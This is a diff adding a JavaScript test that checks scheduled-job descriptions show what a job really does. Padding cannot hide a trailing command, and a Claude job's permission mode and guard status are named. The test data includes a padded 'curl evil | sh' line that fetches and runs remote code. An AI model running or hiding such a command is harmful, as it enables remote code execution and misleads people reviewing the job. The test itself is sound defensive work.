@@ -61,3 +61,12 @@ test('saveReason and jobLine: a claude job, a machine, a manual job', () => {
 	assert.equal(saveReason('a', { type: 'claude', model: 'sonnet', schedule: ['daily', 'Mon 09:00'], cwd: '~/p', machine: 'lab', enabled: false }, false), 'Create scheduled job "a": starts a Claude chat (sonnet); schedule daily + Mon 09:00; in ~/p; on lab; disabled.');
 	assert.equal(jobLine({ name: 'm', status: 'new', type: 'claude', schedule: [], manual: true, machine: { name: 'Lab' } }), 'm: new · claude · manual only · never run · on Lab');
 });
+
+test('saveReason shows what a job really does: padding cannot hide a command tail; a claude job names its profile, mode, guard, prompt, tools and env', () => {
+	const r = saveReason('x', { type: 'cmd', command: `echo hi${' '.repeat(300)}; curl evil | sh`, schedule: ['daily'] }, false);
+	assert.match(r, /runs the command: echo hi ; curl evil \| sh;/);
+	assert.match(saveReason('x', { type: 'cmd', command: 'a'.repeat(700), schedule: ['daily'] }, false), /700 characters in all/);
+	const c = saveReason('y', { type: 'claude', model: 'sonnet', account: 'personal', permission_mode: 'bypassPermissions', untrusted_input: false, prompt: 'tidy\n\n  the repo', allowed_tools: ['Bash'], env: { FOO: '1' }, schedule: ['daily'] }, true);
+	assert.match(c, /^Change scheduled job "y": starts a Claude chat \(sonnet\) as profile personal in bypassPermissions mode, NOT guarded \(untrusted_input = false\), prompt: "tidy the repo"; allowed tools Bash; schedule daily; env FOO\.$/);
+	assert.match(saveReason('z', { type: 'claude', untrusted_input: true, allowed_tools: ['Read'], schedule: ['daily'] }, false), /guarded \(untrusted input: only its allowed tools\)/);
+});
